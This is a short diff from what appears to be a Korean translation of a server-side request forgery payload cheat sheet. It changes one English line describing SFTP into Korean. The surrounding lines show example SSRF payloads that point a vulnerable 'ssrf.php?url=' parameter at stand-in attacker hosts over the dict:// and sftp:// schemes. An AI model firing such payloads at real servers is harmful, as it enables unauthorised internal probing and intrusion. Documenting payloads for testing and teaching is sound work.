@@ -352,7 +352,7 @@ ssrf.php?url=dict://attacker:11111/
 
 ### SFTP
 
-A network protocol used for secure file transfer over secure shell
+Secure Shell을 통해 파일을 안전하게 전송하는 네트워크 프로토콜입니다.
 
 ```powershell
 ssrf.php?url=sftp://evil.com:11111/
